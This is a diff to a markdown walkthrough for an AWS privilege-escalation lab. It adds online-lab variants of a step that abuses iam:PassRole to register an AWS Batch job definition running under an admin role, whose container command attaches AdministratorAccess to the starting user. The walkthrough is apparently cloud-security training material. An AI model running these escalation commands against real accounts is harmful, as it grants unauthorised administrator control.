@@ -93,6 +93,11 @@ aws batch describe-job-queues \
 
 Now register a job definition using the `amazon/aws-cli` container image. Pass the admin role as `jobRoleArn` -- this is where `iam:PassRole` comes into play. The container command attaches `AdministratorAccess` to the starting user.
 
+> [!ONLINE]
+> **Online labs:** Containers in the online labs environment have no outbound internet access, so the Docker Hub image in this step will not pull. Substitute the Lab Image value shown in your lab terminal (export it as `LAB_IMAGE`) for `amazon/aws-cli:latest` -- it already includes the AWS CLI.
+
+**Self-hosted (default):**
+
 ```bash
 STARTING_USER="pl-prod-batch-003-to-admin-starting-user"
 ADMIN_ROLE_ARN="arn:aws:iam::${ACCOUNT_ID}:role/pl-prod-batch-003-to-admin-admin-role"
@@ -104,6 +109,37 @@ aws batch register-job-definition \
     --platform-capabilities FARGATE \
     --container-properties "{
         \"image\": \"amazon/aws-cli:latest\",
+        \"jobRoleArn\": \"$ADMIN_ROLE_ARN\",
+        \"executionRoleArn\": \"$EXECUTION_ROLE_ARN\",
+        \"resourceRequirements\": [
+            {\"type\": \"VCPU\", \"value\": \"0.25\"},
+            {\"type\": \"MEMORY\", \"value\": \"512\"}
+        ],
+        \"networkConfiguration\": {\"assignPublicIp\": \"ENABLED\"},
+        \"command\": [
+            \"iam\", \"attach-user-policy\",
+            \"--user-name\", \"$STARTING_USER\",
+            \"--policy-arn\", \"arn:aws:iam::aws:policy/AdministratorAccess\"
+        ]
+    }"
+```
+
+**Online labs:**
+
+```bash
+# Same command, with the image swapped: use the pre-built private ECR image
+# shown in the lab terminal (LAB_IMAGE) — it already includes the AWS CLI.
+STARTING_USER="pl-prod-batch-003-to-admin-starting-user"
+ADMIN_ROLE_ARN="arn:aws:iam::${ACCOUNT_ID}:role/pl-prod-batch-003-to-admin-admin-role"
+EXECUTION_ROLE_ARN="arn:aws:iam::${ACCOUNT_ID}:role/pl-prod-batch-003-to-admin-execution-role"
+LAB_IMAGE="<the Lab Image value shown in your lab terminal>"
+
+aws batch register-job-definition \
+    --job-definition-name pl-batch-003-privesc-job-def \
+    --type container \
+    --platform-capabilities FARGATE \
+    --container-properties "{
+        \"image\": \"$LAB_IMAGE\",
         \"jobRoleArn\": \"$ADMIN_ROLE_ARN\",
         \"executionRoleArn\": \"$EXECUTION_ROLE_ARN\",
         \"resourceRequirements\": [
@@ -152,11 +188,6 @@ aws batch describe-jobs --jobs "$JOB_ID" \
     --query 'jobs[0].statusReason' --output text
 ```
 
-### Online Labs vs. Self-Hosted
-
-**Self-hosted (default):** the walkthrough above works exactly as written -- the Fargate task or Batch job pulls its container image straight from the public registry.
-
-**Online labs:** in the online labs environment, containers have no outbound internet access, so public registries such as Docker Hub are unreachable and the image pull fails. Use the pre-built private ECR image that ships with the online lab environment instead -- it already has the AWS CLI installed, so drop any `apk add` / `pip install` bootstrapping from the container command and run the same AWS CLI command directly.
 
 ## Verification
 
